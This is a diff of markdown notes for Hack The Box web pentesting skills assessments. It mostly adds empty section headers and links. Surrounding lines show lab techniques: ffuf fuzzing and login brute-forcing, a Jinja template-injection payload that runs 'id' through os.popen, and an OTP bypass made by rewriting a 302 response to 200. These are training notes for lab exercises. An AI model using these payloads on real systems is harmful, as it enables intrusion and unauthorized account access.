@@ -1,20 +1,31 @@
 
 ## HTB Web Pentester Skills Assessments  
 
-- Web proxies 
-- Info gathering 
+- [Web proxies](#web-proxies) 
+- [Info gathering](#info-gathering) 
 - [Fuzzing](#fuzzing) 
-- XSS 
-- SQLi 
-- Command injection 
-- File uploads 
+- [XSS](#xss) 
+- [SQLi](#sqli) 
+- [Command injection](#command-injection) 
+- [File uploads](#file-uploads) 
 - [Server-side attacks](#server-side-attacks) 
-- Brute forcing 
+- [Brute forcing](#brute-forcing) 
 - [Authentication](#authentication) 
-- Web attacks 
-- File inclusion 
+- [Web attacks](#web-attacks) 
+- [File inclusion](#file-inclusion) 
 - [API attacks](#api-attacks) 
-- Common applications 
+- [Common applications](#common-applications) 
+
+---- 
+
+### Web proxies 
+
+
+
+---- 
+
+### Info gathering 
+
 
 
 ---- 
@@ -33,6 +44,30 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://hidden.fu
 
 ---- 
 
+### XSS 
+
+
+
+---- 
+
+### SQLi 
+
+
+
+---- 
+
+### Command injection 
+
+
+
+---- 
+
+### File uploads 
+
+
+
+---- 
+
 ### Server side attacks 
 
 ```bash 
@@ -46,6 +81,12 @@ Or `{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read(
 
 ---- 
 
+### Brute forcing 
+
+
+
+---- 
+
 ### Authentication 
 
 ```bash
@@ -56,6 +97,18 @@ ffuf -w ./sa.txt -u http://{{IP}}/login.php -X POST -H "Content-Type: applicatio
 ```
 
 At OTP page force open /profile.php then use Burp to change *302 Found* => **200 OK**. 
+
+---- 
+
+### Web attacks 
+
+
+
+---- 
+
+### File inclusion 
+
+
 
 ---- 
 
@@ -79,3 +132,8 @@ Finally call `GET /api/v2/suppliers/current-user/cv` to get the flag in base64.
 
 ---- 
 
+### Common applications 
+
+
+
+---- 
